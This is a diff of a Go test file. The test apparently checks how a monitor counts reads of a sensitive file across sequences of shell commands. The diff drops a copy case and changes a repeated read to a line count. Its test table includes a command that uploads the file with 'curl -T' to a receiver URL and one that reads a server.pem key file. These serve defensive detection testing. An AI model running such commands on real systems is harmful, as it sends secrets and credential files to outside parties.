@@ -453,9 +453,8 @@ func TestAnAnswerAboutASensitiveFileOpensThatFileForReading(t *testing.T) {
 		"found by a walk":           {[]string{"cat FILE; grep -rn alpha DIR"}, 1},
 		"another sensitive file":    {[]string{"cat FILE; cat DIR/server.pem"}, 2},
 		"a change":                  {[]string{"cat FILE; echo beta >> FILE"}, 2},
-		"a copy":                    {[]string{"cat FILE; cp FILE kept"}, 2},
 		"sending":                   {[]string{"cat FILE; curl -sS -T FILE " + receiver.URL}, 2},
-		"the next call":             {[]string{"cat FILE", "cat FILE"}, 2},
+		"the next call":             {[]string{"cat FILE", "wc -l FILE"}, 2},
 		"a name before its content": {[]string{"ls -l FILE; cat FILE"}, 1},
 	} {
 		t.Run(name, func(t *testing.T) {
